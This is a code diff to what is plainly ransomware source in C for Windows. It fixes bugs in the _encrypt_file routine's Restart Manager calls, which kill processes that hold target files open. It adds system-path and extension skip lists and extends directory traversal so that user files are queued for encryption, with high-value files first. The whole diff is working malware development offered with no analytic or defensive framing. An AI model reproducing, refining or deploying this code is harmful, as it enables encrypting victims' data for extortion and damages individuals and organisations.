@@ -268,13 +268,13 @@ void _encrypt_file(WCHAR* filePath) {
                 WCHAR szSessionKey[CCH_RM_SESSION_KEY + 1];
                 _memset(szSessionKey, 0, sizeof(szSessionKey));
 
-                if (dwError = pRmStartSession(&dwSession, 0, szSessionKey) == ERROR_SUCCESS) {
-                    if (dwError = pRmRegisterResources(dwSession, 1, (LPCWSTR*)&filePath, 0, NULL, 0, NULL) == ERROR_SUCCESS) {
+                if ((dwError = pRmStartSession(&dwSession, 0, szSessionKey)) == ERROR_SUCCESS) {
+                    if ((dwError = pRmRegisterResources(dwSession, 1, (LPCWSTR*)&filePath, 0, NULL, 0, NULL)) == ERROR_SUCCESS) {
                         DWORD dwReason;
                         UINT nProcInfoNeeded;
                         UINT nProcInfo = 10;
                         RM_PROCESS_INFO rgpi[10];
-                        if (dwError = pRmGetList(dwSession, &nProcInfoNeeded, &nProcInfo, rgpi, &dwReason) == ERROR_SUCCESS) {
+                        if ((dwError = pRmGetList(dwSession, &nProcInfoNeeded, &nProcInfo, rgpi, &dwReason)) == ERROR_SUCCESS) {
                             for (UINT i = 0; i < nProcInfo; i++) {
                                 if (rgpi[i].ApplicationType != RmExplorer && rgpi[i].ApplicationType != RmCritical && GetCurrentProcessId() != rgpi[i].Process.dwProcessId) {
                                     HANDLE hProcess = OpenProcess(SYNCHRONIZE | PROCESS_TERMINATE, 0, rgpi[i].Process.dwProcessId);
@@ -352,6 +352,27 @@ void _encrypt_file(WCHAR* filePath) {
     }
 }
 
+static BOOL _has_ci(const WCHAR* s, const WCHAR* n) {
+    int ln = lstrlenW(n);
+    for (const WCHAR* p = s; *p; p++) if (_prefix_ci(p, n, ln)) return TRUE;
+    return FALSE;
+}
+static BOOL _path_skip(const WCHAR* p) {
+    static const WCHAR* f[] = { L"\\Windows\\WinSxS", L"\\Windows\\servicing", L"\\Windows\\System32\\DriverStore", L"\\Windows\\assembly", L"\\Windows\\Microsoft.NET", L"\\Windows\\Installer", L"\\Windows\\SoftwareDistribution", L"\\$Recycle.Bin", L"\\System Volume Information", L"\\ProgramData\\Microsoft\\Windows\\WER", L"\\ProgramData\\Package Cache", 0 };
+    for (int i = 0; f[i]; i++) if (_has_ci(p, f[i])) return TRUE;
+    return FALSE;
+}
+static BOOL _ext_skip(const WCHAR* name) {
+    static const WCHAR* x[] = { L".exe", L".dll", L".sys", L".mui", L".tmp", L".log", L".lnk", L".url", L".chk", L".etl", L".dmp", L".cab", L".msp", RANSOM_EXT, 0 };
+    int n = lstrlenW(name);
+    for (int i = n - 1; i >= 0; i--) {
+        if (name[i] == L".") {
+            for (int k = 0; x[k]; k++) if (!lstrcmpiW(name + i, x[k])) return TRUE;
+            return FALSE;
+        }
+    }
+    return FALSE;
+}
 void find_files_recursive(LPCWSTR dirPath)
 {
     DWORD dwO;
@@ -388,24 +409,7 @@ void find_files_recursive(LPCWSTR dirPath)
 
                 if (!(fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) && lstrcmpW(fd.cFileName, NOTE_FILE_NAME) != 0)
                 {
-                    for (int i = lstrlenW(fd.cFileName) - 1; i >= 0; i--) {
-                        if (fd.cFileName[i] == L'.') {
-                            if (
-                                lstrcmpiW(fd.cFileName + i, L".exe") == 0
-                                ||
-                                lstrcmpiW(fd.cFileName + i, L".dll") == 0
-                                ||
-                                lstrcmpiW(fd.cFileName + i, L".sys") == 0
-                                ||
-                                lstrcmpiW(fd.cFileName + i, L".mui") == 0
-                                ||
-                                lstrcmpiW(fd.cFileName + i, RANSOM_EXT) == 0
-                                ) {
-                                goto skip;
-                            }
-                            else break;
-                        }
-                    }
+                    if (_ext_skip(fd.cFileName)) goto skip;
 
                     QUEUE* q = is_high_value(fd.cFileName) ? &que_h : &que_f;
                     while (_que_push(q, localDir, FALSE) == 0) {
@@ -460,19 +464,25 @@ void find_paths_recursive(LPWSTR dirPath)
         {
             do
             {
-                if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)
+                                if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY)
                 {
                     if (_prefix_ci(fd.cFileName, L"ntuser.dat", 10)) goto skip;
-                for (DWORD i = 0; i < _countof(black); ++i) {
-                        if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) {
-                            goto skip;
-                        }
+                    for (DWORD i = 0; i < _countof(black); ++i) {
+                        if (black[i] && !lstrcmpiW(fd.cFileName, black[i])) goto skip;
                     }
-
                     lstrcpyW(localDir, dirPath);
                     lstrcatW(localDir, L"\\");
                     lstrcatW(localDir, fd.cFileName);
                     find_paths_recursive(localDir);
+                }
+                else {
+                    if (lstrcmpW(fd.cFileName, NOTE_FILE_NAME) == 0) goto skip;
+                    if (_ext_skip(fd.cFileName)) goto skip;
+                    lstrcpyW(localDir, dirPath);
+                    lstrcatW(localDir, L"\\");
+                    lstrcatW(localDir, fd.cFileName);
+                    QUEUE* q = is_high_value(fd.cFileName) ? &que_h : &que_f;
+                    while (_que_push(q, localDir, FALSE) == 0);
                 }
             skip:;
             } while (FindNextFileW(hIter, &fd));
@@ -647,8 +657,8 @@ void entry() {
         DWORD dwNumberOfProcessors = lcSysInfo.dwNumberOfProcessors;
 
         DWORD dwNumberOfThreads = dwNumberOfProcessors * 4;
-    if (dwNumberOfThreads < 2) dwNumberOfThreads = 2;
-    if (dwNumberOfThreads > 64) dwNumberOfThreads = 64;
+        if (dwNumberOfThreads < 2) dwNumberOfThreads = 2;
+        if (dwNumberOfThreads > 64) dwNumberOfThreads = 64;
         DWORD dwNumberOfThreadsDivideBy2 = dwNumberOfThreads / 2;
 
         _que_initialize(&que_f, dwNumberOfThreads * 6);
